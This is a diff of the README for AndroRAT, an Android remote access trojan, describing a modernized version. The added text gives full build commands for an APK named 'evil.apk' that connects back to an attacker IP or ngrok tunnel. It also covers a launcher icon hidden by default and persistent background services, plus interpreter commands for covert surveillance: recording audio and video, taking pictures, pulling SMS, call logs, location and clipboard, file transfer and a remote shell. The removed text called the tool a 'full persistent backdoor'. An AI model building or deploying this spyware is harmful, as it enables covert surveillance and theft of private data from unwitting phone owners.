@@ -1,154 +1,140 @@
-**Disclaimer** : This software is meant for educational purposes only. I'm not responsible for any malicious use of the app.
-# AndroRAT 
+# AndroRAT
 
-[![MIT License](https://img.shields.io/badge/license-MIT-blue.svg)](https://opensource.org/licenses/MIT) 
-[![Twitter Follow](https://img.shields.io/twitter/follow/karma9874?label=Follow&style=social)](https://twitter.com/karma9874)
-[![GitHub followers](https://img.shields.io/github/followers/karma9874?label=Follow&style=social)](https://github.com/karma9874)
+**Disclaimer**: This software is meant for educational and security-research purposes only, on devices you own or are explicitly authorized to test. I'm not responsible for any malicious use of the app.
 
-AndroRAT is a tool designed to give the control of the android system remotely and retrieve informations from it. Androrat is a client/server application developed in Java Android for the client side and the Server is in Python.
+[![MIT License](https://img.shields.io/badge/license-MIT-blue.svg)](https://opensource.org/licenses/MIT)
 
-##### AndroRAT will work on device from Android 4.1 (Jelly Bean) to Android 9.0 (Oreo) (API 16 to API 28)
+AndroRAT is a client/server remote administration tool for Android: the client is a Java Android app and the server is a Python console. This repository is a 2026 modernization of the original [karma9874/AndroRAT](https://github.com/karma9874/AndroRAT) project (MIT).
 
-> AndroRAT also works on Android 10 (Q) but some of the interpreter command will be unstable. 
+## What changed in this modernization (v2.0)
 
-## Screenshots
+**Android client**
+- Gradle 8.11.1, Android Gradle Plugin 8.9.2, Java 17
+- `compileSdk` / `targetSdk` 35 (Android 15), `minSdk` 23 (Android 6.0)
+- AndroidX AppCompat 1.7.0, ConstraintLayout 2.2.1
+- Foreground services with declared `foregroundServiceType` (dataSync, microphone, camera) for Android 14+ compliance
+- Explicit `android:exported` for every component (Android 12+ requirement)
+- Runtime permission flow (SMS, call logs, camera, microphone, location, phone state, notifications)
+- Android 11+ "All files access" (`MANAGE_EXTERNAL_STORAGE`) request for the shell file browser
+- Scoped-storage handling, `POST_NOTIFICATIONS`, media permissions, background location permission
+- Crash-resistant payloads: permission failures, missing hardware, `null` intents and camera failures are handled instead of crashing the service
 
-![AndroRAT](Screenshots/5.jpg "AndroRAT in action")
-## Features of AndroRAT 
-* Full persistent backdoor
-* ~~Fully undetectable by any antivirus scanner [VirusTotal](https://www.virustotal.com/gui/file/e900b5d37ad8c8f79ca000b148253af04696a85fdfc245861cfb226dd86562df/detection)~~
-* Invisible icon on install
-* Light weight apk which runs 24*7 in background
-* App starts automatically on boot up 
-* Can record audio, video, take picture from both camera
-* Browse call logs and SMS logs
-* Get current location, sim card details ,ip, mac address of the device
+**Python server / builder**
+- No more line-index smali editing: the builder patches `config.smali` by symbol anchors and supports both the modern `.field ... = value` layout and the legacy `const` + `sput` layout
+- I/O hardening: recvall limits, closed-socket handling, timeouts
+- Fixed the `putFile` filename bug, the `getFile` cleanup bug and the unsatisfiable Python-version check
+- Input validation for IP/port, no shell string interpolation for build/sign commands
+- Bundled tooling updated: apktool 3.0.3, uber-apk-signer 1.3.0
 
+## Requirements
 
-## Prerequisites
-AndroRAT requires Python3 and JAVA (or Android Studio)
+| Component | Requirement |
+|:---------|:-----------|
+| PC | Windows 10/11 or Linux |
+| Phone | Android 6.0 (API 23) → Android 15 (API 35) |
+| Server | Python 3.6+, Java 17+ |
+| Android build | Android SDK platform 35, JDK 17 |
 
 ## Installation
-```
+
+```bash
 git clone https://github.com/karma9874/AndroRAT.git
 cd AndroRAT
 pip install -r requirements.txt
 ```
-#### Note: 
-While cloning the repository using Git bash on Windows, you may get the following error:
-> error: unable to create file \<filename>: Filename too long
 
-This is because the Git has a limit of 4096 characters for a filename, except on Windows when Git is compiled with msys. It uses an older version of the Windows API and there's a limit of 260 characters for a filename. 
+## Usage
 
-You can circumvent this by setting `core.longpaths` to `true`.
+### Build an APK
 
-> git config --system core.longpaths true
+```bash
+# Direct IP/port
+python3 androRAT.py --build -i 192.168.1.10 -p 8000 -o evil.apk
 
-You must run Git bash with administrator privileges. 
+# Through an ngrok TCP tunnel (starts the listener too)
+python3 androRAT.py --build --ngrok -p 8000 -o evil.apk
 
-## Usage (Windows and Linux)
-
-* To get the control panel of the app dial `*#*#1337#*#*` (For now it has only two options `Restart Activity` and `Uninstall`)
-> Note: In order to use this feature in some devices you need to enable the option `display pop-up windows running in background` from the settings.
-
-### Available Modes
-* `--build` - for building the android apk 
-* `--ngrok` - for using ngrok tunnel (over the internet)
-* `--shell` - getting an interactive shell of the device
-
-### `build` mode
-
-```
-Usage:
-  python3 androRAT.py --build --ngrok [flags]
-  Flags:
-    -p, --port              Attacker port number (optional by default its set to 8000)
-    -o, --output            Name for the apk file (optional by default its set to "karma.apk")
-    -icon, --icon           Visible icon after installing apk (by default set to hidden)
+# Visible launcher icon (hidden by default)
+python3 androRAT.py --build -i 192.168.1.10 -p 8000 -icon -o evil.apk
 ```
 
-```
-Usage:
-  python3 androRAT.py --build [flags]
-  Flags:
-    -i, --ip                Attacker IP address (required)
-    -p, --port              Attacker port number (required)
-    -o, --output            Name for the apk file (optional)
-    -icon, --icon           Visible icon after installing apk (by default set to hidden)
-```
+Flags:
+- `-i, --ip` attacker IP the device connects to
+- `-p, --port` listener port
+- `-o, --output` output APK name (default `karma.apk`)
+- `-icon, --icon` keep the launcher icon visible after install
+- `--ngrok` use an ngrok TCP tunnel instead of a reachable public IP
 
-Or you can manually build the apk by importing [Android Code](Android_Code) folder to Android Studio and changing the IP address and port number in [config.java](Android_Code/app/src/main/java/com/example/reverseshell2/config.java) file and then you can generate the signed apk from `Android Studio -> Build -> Generate Signed APK(s)`
-### `shell` mode
-```
-Usage:
-  python3 androRAT.py --shell [flags]
-  Flags:
-    -i, --ip                Listner IP address
-    -p, --port              Listner port number
-```
-After running the `shell` mode you will get an interpreter of the device  
+The builder decodes the prebuilt APK in `Compiled_apk/`, patches the embedded IP/port, rebuilds it with apktool and signs it with uber-apk-signer.
 
-Commands which can run on the interpreter
-```
-    deviceInfo                 --> returns basic info of the device
-    camList                    --> returns cameraID  
-    takepic [cameraID]         --> Takes picture from camera
-    startVideo [cameraID]      --> starts recording the video
-    stopVideo                  --> stop recording the video and return the video file
-    startAudio                 --> starts recording the audio
-    stopAudio                  --> stop recording the audio
-    getSMS [inbox|sent]        --> returns inbox sms or sent sms in a file 
-    getCallLogs                --> returns call logs in a file
-    shell                      --> starts a sh shell of the device
-    vibrate [number_of_times]  --> vibrate the device number of time
-    getLocation                --> return the current location of the device
-    getIP                      --> returns the ip of the device
-    getSimDetails              --> returns the details of all sim of the device
-    clear                      --> clears the screen
-    getClipData                --> return the current saved text from the clipboard
-    getMACAddress              --> returns the mac address of the device
-    exit                       --> exit the interpreter
-```
-In the sh shell there are some sub commands
-```
-    get [full_file_path]        --> donwloads the file to the local machine (file size upto 15mb)
-    put [filename]              --> uploads the file to the android device
+### Listen / interactive shell
+
+```bash
+python3 androRAT.py --shell -i 0.0.0.0 -p 8000
 ```
 
-## Examples
+After the device connects you get an interpreter:
 
-* To build the apk using ngrok which will also set the listner:
-```python3 androRAT.py --build --ngrok -o evil.apk```
+```
+deviceInfo                 --> returns basic info of the device
+camList                    --> returns cameraID
+takepic [cameraID]         --> takes picture from camera
+startVideo [cameraID]      --> starts recording the video
+stopVideo                  --> stop recording the video and return the video file
+startAudio                 --> starts recording the audio
+stopAudio                  --> stop recording the audio
+getSMS [inbox|sent]        --> returns inbox sms or sent sms in a file
+getCallLogs                --> returns call logs in a file
+shell                      --> starts an interactive sh shell of the device
+vibrate [number_of_times]  --> vibrate the device number of time
+getLocation                --> return the current location of the device
+getIP                      --> returns the ip of the device
+getSimDetails              --> returns the details of all sim of the device
+clear                      --> clears the screen
+getClipData                --> return the current saved text from the clipboard
+getMACAddress              --> returns the mac address of the device
+exit                       --> exit the interpreter
+```
 
-* To build the apk using desired ip and port:
-```python3 androRAT.py --build -i 192.169.x.x -p 8000 -o evil.apk```
+Inside the `shell` there are sub-commands:
+```
+get [full_file_path]       --> downloads the file to the local machine (up to 15 MB)
+put [filename]             --> uploads the file to the android device
+```
 
-* To get the interpreter:
-```python3 androRAT.py --shell -i 0.0.0.0 -p 8000```
+### Phone-side setup
 
-## Interpreter Examples
-* Generating APK
-<p align="center">
-  <img src="Screenshots/6.JPG" width="800"/>
-</p>
-------------------------------------------------------------------------------------------------------------------------------  
+After installing the APK, open it once and grant the prompted runtime permissions. For full functionality also grant:
+- "Display over other apps" (overlay) permission
+- "All files access" (Android 11+)
+- Battery-optimization exemption if the OEM kills background services aggressively
 
-* Some interpreter Commands 
-<p align="center">
-  <img src="Screenshots/1.JPG" width="800"/>
-</p>
-------------------------------------------------------------------------------------------------------------------------------
+The hidden control panel can be opened by dialing `*#*#1337#*#*` (restart / uninstall).
 
-## Supporters:
-[![rayep](https://avatars.githubusercontent.com/u/40718616?v=4&s=60)](https://github.com/rayep)
+## Manual Android build
 
-## TODO
-* ~~Ngrok support~~
-* Set up multi client
-* Add screenshot command
+```bash
+cd Android_Code
+./gradlew assembleDebug         # app/build/outputs/apk/debug/app-debug.apk
+./gradlew assembleRelease       # release APK is signed with the debug key (lab default)
+```
 
+To refresh the APK template used by the Python builder after changing the client:
+
+```bash
+cd ..
+java -jar Jar_utils/apktool.jar d Android_Code/app/release/app-release.apk -o Compiled_apk -f
+```
+
+`Android_Code/app/release/app-release.apk` is the current prebuilt client.
+
+## Platform notes
+
+- Android 14+ blocks installing apps that target API < 23; this build targets API 35.
+- Camera/microphone access from the background is restricted by modern Android versions; the payload services request the proper foreground-service types, but OEMs and OS versions still vary.
+- SMS, call log and location access require explicit runtime grants, and some permissions (e.g. background location) need a second grant in Settings.
+- The release APK is signed with the Android debug key for lab reproducibility. Never use that key for anything real.
 
 ## License
-AndroRAT is licensed under MIT license take a look at the [LICENSE](LICENSE) for more information.
 
-
+MIT. Original project by [karma9874](https://github.com/karma9874); see [LICENSE](LICENSE).
